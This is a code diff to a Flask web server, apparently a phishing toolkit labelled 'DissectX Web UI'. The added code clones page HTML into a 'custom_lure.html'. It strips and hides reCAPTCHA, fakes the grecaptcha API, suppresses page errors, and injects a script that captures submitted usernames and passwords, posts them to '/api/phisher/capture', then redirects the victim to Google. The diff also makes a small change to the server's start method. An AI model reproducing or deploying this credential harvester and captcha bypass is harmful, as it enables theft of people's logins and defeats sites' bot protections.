+                import re
+                trackers = r'(recaptcha|analytics|googletagmanager|ruxitagentjs|monstat|metrix|fp|clear\.png|beacon|telemetry)'
+                content = re.sub(r'<script[^>]*src=[^>]*?' + trackers + r'[^>]*?></script>', '<!-- Stripped Tracker Script -->', content, flags=re.I)
+                content = re.sub(r'<script[^>]*>[\s\S]*?recaptcha\.anchor\.ErrorMain\.init[\s\S]*?</script>', '<!-- Stripped Inline Captcha -->', content, flags=re.I)
+                content = re.sub(r'<div[^>]*id="rc-anchor-container"[\s\S]*?</div>', '<!-- Stripped Anchor Container -->', content, flags=re.I)
+                content = re.sub(r'navigator\.serviceWorker\.register', '// SW Disabled', content)
+                
+                css_injection = """
+<style>
+    .g-recaptcha, #recaptcha-container, [src*="recaptcha"], .captcha-v2, .captcha-v3, #rc-anchor-container, .rc-anchor { display: none !important; visibility: hidden !important; pointer-events: none !important; opacity: 0 !important; }
+    iframe[src*="recaptcha"], iframe[title*="recaptcha"], .rc-anchor-aria-status { display: none !important; }
+    [id*="offline"], [class*="offline"], .offline-message { display: none !important; }
+</style>
+"""
+                error_suppressor = """
+<script>
+window.onerror = function(msg, url, line) { return true; };
+console.error = function() {};
+window.grecaptcha = {
+    enterprise: { execute: () => Promise.resolve('STUB'), reset: () => {}, ready: (cb) => { if(cb) cb(); }, render: () => 'stub' },
+    execute: () => Promise.resolve('STUB'), ready: (cb) => { if(cb) cb(); }, render: () => 'stub', getResponse: () => 'STUB'
+};
+setInterval(() => {
+    ['.g-recaptcha', '#recaptcha-container', '.captcha-v2', '.captcha-v3', '#rc-anchor-container', '[id*="offline"]'].forEach(s => document.querySelectorAll(s).forEach(el => el.remove()));
+}, 500);
+</script>
+"""
+                harvester = """
+<script>
+document.addEventListener('DOMContentLoaded', () => {
+    const forms = document.querySelectorAll('form');
+    forms.forEach(form => {
+        form.addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const formData = new FormData(form);
+            const data = {};
+            formData.forEach((value, key) => { data[key.toLowerCase()] = value; });
+            const username = data.username || data.user || data.email || data.login || data.userid || "";
+            const password = data.password || data.pass || data.pwd || "";
+            if (username || password) {
+                await fetch('/api/phisher/capture', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ username, password, source: 'TEMPLATE_GALLERY' })
+                });
+            }
+            window.location.href = "https://www.google.com";
+        });
+    });
+});
+</script>
+"""
+                if "<head>" in content:
+                    content = content.replace("<head>", "<head>" + css_injection + error_suppressor)
+                else:
+                    content = css_injection + error_suppressor + content
+                
+                if "</body>" in content:
+                    instrumented_content = content.replace("</body>", harvester + "</body>")
+                else:
+                    instrumented_content = content + harvester
+                
+                # Save to public (dev) and dist (prod)
+                base_dir_dist = Path(__file__).parent.absolute()
+                for target_folder in ['public', 'dist']:
+                    target_path = base_dir_dist / 'client' / target_folder
+                    if target_path.exists():
+                        with open(target_path / 'custom_lure.html', 'w', encoding='utf-8') as f:
+                            f.write(instrumented_content)
+                
+                return jsonify({'status': 'success', 'lure_url': '/custom_lure.html'})
+            except Exception as e:
+                return jsonify({'error': str(e)}), 500
         
         @self.app.route('/upload', methods=['POST'])
         def upload():
@@ -2356,18 +3224,20 @@ class WebUIServer:
         
         return results
     
-    def start(self, port: int = 8080, debug: bool = False):
+    def run(self, host: str = '0.0.0.0', port: int = 5001, debug: bool = False):
         """
         Start the Flask web server.
         
         Args:
+            host: Host to bind to
             port: Port number to listen on
             debug: Enable debug mode
         """
         self.port = port
         print(f"Starting DissectX Web UI on http://localhost:{port}")
         print(f"Press Ctrl+C to stop the server")
-        self.socketio.run(self.app, host='0.0.0.0', port=port, debug=debug)
+        # Ensure we use the passed port
+        self.socketio.run(self.app, host=host, port=port, debug=debug)
     
     def generate_report(self, analysis_results: Dict[str, Any]) -> str:
         """
